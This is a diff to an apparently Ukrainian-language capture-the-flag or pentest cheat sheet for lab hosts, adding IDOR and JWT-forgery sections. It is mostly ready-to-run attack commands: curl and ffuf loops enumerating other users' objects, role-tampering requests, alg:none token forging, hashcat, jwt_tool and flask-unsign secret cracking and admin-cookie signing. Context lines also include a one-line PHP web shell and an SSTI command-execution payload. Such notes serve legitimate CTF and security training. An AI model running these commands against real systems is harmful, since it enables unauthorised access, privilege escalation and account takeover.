@@ -162,6 +162,19 @@ sqlmap -u "http://10.0.N0.10/item?id=1" --batch --dump   # автомат
 echo '<?php system($_GET["c"]); ?>' > sh.phtml     # upload web shell (обхід .php)
 ```
 
+### IDOR / Broken Access Control
+Доступ до чужого об'єкта за `id` без перевірки власника — підвид Broken Access Control (OWASP A01).
+```bash
+for i in $(seq 1 50); do echo -n "$i: "; curl -s -b "session=<наша>" \
+  "http://10.0.N0.10/api/user/$i" | head -c 80; echo; done   # перебір чужих id
+ffuf -s -w <(seq 1 1000) -b "session=<наша>" -u "http://10.0.N0.10/invoice?id=FUZZ" -fs 0
+# ролі/функції без доступу: /admin, /export, /config під звичайною сесією
+curl -s -b "session=<наша>" http://10.0.N0.10/admin                 # віддає → missing authz
+# параметр-тамперинг: підміни роль/власника у тілі запиту
+curl -s -X POST -b "session=<наша>" -d 'role=admin&user_id=1' http://10.0.N0.10/profile
+```
+> Флаги/креди часто лежать саме за IDOR: `/api/user/1` = акаунт адміна.
+
 ---
 
 ## 5. Flask / Python
@@ -176,8 +189,22 @@ curl -s "http://10.0.N0.10:5000/?name={{cycler.__init__.__globals__.os.popen('id
 curl -s "http://10.0.N0.10:5000/неіснуючий"        # шукай "Werkzeug Debugger"/Traceback
 # API / JWT:
 curl -s -X POST http://10.0.N0.10:5000/api/login -d '{"u":"admin","p":"admin"}' -H 'Content-Type: application/json'
-# JWT → jwt.io → alg:none / слабкий секрет
 ```
+
+### JWT Manipulation (підробка токена)
+Три класичні діри: `alg:none`, слабкий/дефолтний секрет, RS256→HS256 confusion. Підробка токена = обхід авторизації (Broken Access Control).
+```bash
+echo "<JWT>" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null   # декод payload: шукай user/role/admin
+# 1) alg:none — викинути підпис:
+python3 -c 'import jwt;print(jwt.encode({"user":"admin","role":"admin"},"",algorithm="none"))'
+# 2) слабкий секрет — брутфорс офлайн (НЕ по мережі → не брутфорс цілі, 3.9 ок):
+hashcat -m 16500 jwt.txt /usr/share/wordlists/rockyou.txt          # знайшов секрет → підписуй свій
+jwt_tool "<JWT>" -C -d /usr/share/wordlists/rockyou.txt            # або jwt_tool
+# 3) Flask session cookie (підписаний SECRET_KEY):
+flask-unsign --unsign --cookie "<cookie>" --wordlist /usr/share/wordlists/rockyou.txt
+flask-unsign --sign --cookie "{'user':'admin'}" --secret '<знайдений>'
+```
+> Знайшов `SECRET_KEY` через SSTI `{{config}}`, LFI чи `.env` — одразу підписуй токен адміна, брутфорс не потрібен.
 
 ---
 
